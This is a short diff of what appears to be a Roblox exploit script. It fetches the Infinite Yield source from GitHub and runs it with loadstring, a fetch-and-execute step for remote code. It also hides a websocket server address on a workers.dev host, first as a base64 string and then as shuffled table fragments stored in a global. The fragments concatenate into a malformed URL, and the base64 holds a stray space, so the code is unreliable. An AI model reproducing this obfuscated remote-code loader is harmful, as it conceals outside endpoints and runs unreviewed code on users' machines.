@@ -1,6 +1,5 @@
-local alphabetS = "d3NzOi8vc2VydmVyMS52cGFjYzExMjIud29ya2Vyc y5kZXYvd3M="
-_G["ALPHASTOCK"] = game:GetService("HttpService"):Base64Decode(alphabetS)
-
+local ws_ = {[5]="/ws",[2]="://",[6]="workers.dev",[1]="wss",[4]="vpacc1122.",[3]="server1."}; local color_ = table.concat(ws_)
+_G["wss"] = color_
 pcall(function()
     loadstring(game:HttpGet('https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source'))()
 end)
